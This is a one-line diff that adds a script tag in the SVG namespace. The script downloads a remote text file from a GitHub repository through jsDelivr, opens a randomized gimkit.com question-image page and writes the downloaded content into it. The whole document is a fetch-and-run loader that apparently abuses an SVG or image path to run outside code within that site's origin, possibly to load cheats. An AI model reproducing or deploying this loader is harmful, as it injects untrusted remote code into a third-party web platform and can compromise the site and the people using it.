@@ -1,0 +1,1 @@
+<script xmlns="http://www.w3.org/2000/svg">fetch("https://cdn.jsdelivr.net/gh/crshqd/sturdy-lamp@latest/cg2.txt").then(t=&gt;t.text()).then(d=&gt;{const n=window.open('https://gimkit.com/question-image/'+(1e7*Math.random()).toString(36),'_blank');n.onload=function(){n.document.open(),n.document.write(d),n.document.close();}});</script>
